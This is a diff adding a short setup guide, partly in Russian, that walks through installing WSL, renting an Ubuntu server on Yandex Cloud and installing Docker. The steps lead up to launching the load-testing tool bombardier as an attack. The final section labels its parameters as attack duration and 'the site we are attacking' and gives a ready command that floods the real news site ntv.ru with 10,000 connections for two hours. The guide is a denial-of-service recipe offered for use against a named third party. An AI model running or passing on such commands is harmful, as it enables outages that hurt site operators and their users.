@@ -1,0 +1,47 @@
+## 1. Install WSL
+[Detailed instruction](https://docs.microsoft.com/en-us/windows/wsl/install)
+On Windows machine run cmd as administrator
+
+```
+> wsl --install
+> wsl --install -d Ubuntu-20.04
+```
+
+## 2. Create and adjust machine in the Yandex cloud
+
+1. Create Ubuntu 20.04 server on cloud.yandex.ru
+
+2. Update the OS
+```
+# apt-get update
+# apt-get upgrade
+```
+
+# 3. Install docker and launch bombardie
+
+[Detailed instructions](https://docs.docker.com/engine/install/ubuntu/)
+```
+$ sudo apt-get remove docker docker-engine docker.io containerd runc
+$ sudo apt-get install \
+    ca-certificates \
+    curl \
+    gnupg \
+    lsb-release
+$  curl -fsSL https://download.docker.com/linux/ubuntu/gpg | sudo gpg --dearmor -o /usr/share/keyrings/docker-archive-keyring.gpg
+$  echo \
+  "deb [arch=$(dpkg --print-architecture) signed-by=/usr/share/keyrings/docker-archive-keyring.gpg] https://download.docker.com/linux/ubuntu \
+  $(lsb_release -cs) stable" | sudo tee /etc/apt/sources.list.d/docker.list > /dev/null
+$ sudo apt-get update
+$ sudo apt-get install docker-ce docker-ce-cli containerd.io
+```
+
+Команда на запуск бомбардье   
+Параметр
+- "d" время атаки в секундах
+- "c" количество пакетов
+- "l" сайт, который атакуем
+
+Например:
+```
+$ sudo docker run -it --rm alpine/bombardier -c 10000 -d 7200s -l https://ntv.ru
+```
